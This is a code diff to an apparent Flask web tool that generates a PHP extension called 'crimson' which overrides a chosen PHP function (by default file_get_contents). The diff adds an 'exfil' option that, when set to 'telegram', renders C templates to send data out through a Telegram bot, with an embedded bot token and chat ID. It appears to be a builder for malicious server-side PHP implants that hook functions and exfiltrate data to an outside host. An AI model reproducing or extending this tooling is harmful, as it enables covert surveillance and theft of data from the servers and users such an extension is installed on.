@@ -101,9 +101,9 @@ PHP_SRC = '/php-src'
 @app.route('/generate-extension')
 @login_required
 def generate_extension():
-    modify_functions_flag = request.args.get('modify_functions', 'false').lower() == 'true'
+    #modify_functions_flag = request.args.get('modify_functions', 'false').lower() == 'true'
     target_function = request.args.get('target_function', 'file_get_contents')
-
+    exfil = request.args.get('exfil', 'false').lower()
 
     import subprocess, shutil, os
     output_log = []
@@ -121,17 +121,35 @@ def generate_extension():
         output_log.append("$ ./ext_skel.php --ext crimson --vendor tmp\n" + result.stdout + result.stderr)
         
         os.chdir(directory_path)
+
+        function_required = ''
+        extra_functionality = ''
+        extra_includes = ''
+        # if we want to use exfiltration functionality,
+        match exfil:
+            case 'telegram':
+                function_required = render_template('php_extensions/https/https_function_telegram_debug.c')
+                extra_functionality = render_template(
+                    'php_extensions/https/https_call_telegram.c', 
+                    message='Hello from Crimson!', 
+                    telegram_chat_id='684358481', 
+                    telegram_bot_token='bot8696463390:AAEymjWyzzPDfcOFXbI_lkGvMIaOKJBz_TU'
+                )
+                extra_includes = render_template('php_extensions/https/https_base_debug.c', exfil_method = function_required)
+            case _:
+                # TODO: Just create a simple extension
+                pass
+            
+        # TODO: should check if modify functions is set instead.
+        buffer = render_template('php_extensions/modify_functions/ext.c', extension_name='crimson', target_function=target_function, other_functionality=extra_functionality, other_includes=extra_includes)
         
-        # If we want to modify functions
-        if modify_functions_flag:
-            buffer = render_template('php_extensions/modify_functions/ext.c', extension_name='crimson', target_function=target_function)
-            with open('crimson.c', 'w') as f:
-                f.write(buffer)
-            output_log.append(f"\n✓ Modified crimson.c with custom {target_function} implementation")
-            buffer = render_template('php_extensions/modify_functions/php_ext.h', extension_name='crimson', target_function=target_function)
-            with open('php_crimson.h', 'w') as f:
-                f.write(buffer)
-            output_log.append(f"\n✓ Modified php_crimson.h with custom {target_function} declarations")
+        with open('crimson.c', 'w') as f:
+            f.write(buffer)
+        output_log.append(f"\n✓ Modified crimson.c with custom {target_function} implementation")
+        buffer = render_template('php_extensions/modify_functions/php_ext.h', extension_name='crimson', target_function=target_function)
+        with open('php_crimson.h', 'w') as f:
+            f.write(buffer)
+        output_log.append(f"\n✓ Modified php_crimson.h with custom {target_function} declarations")
             
         
         result = subprocess.run(['phpize'], capture_output=True, text=True)
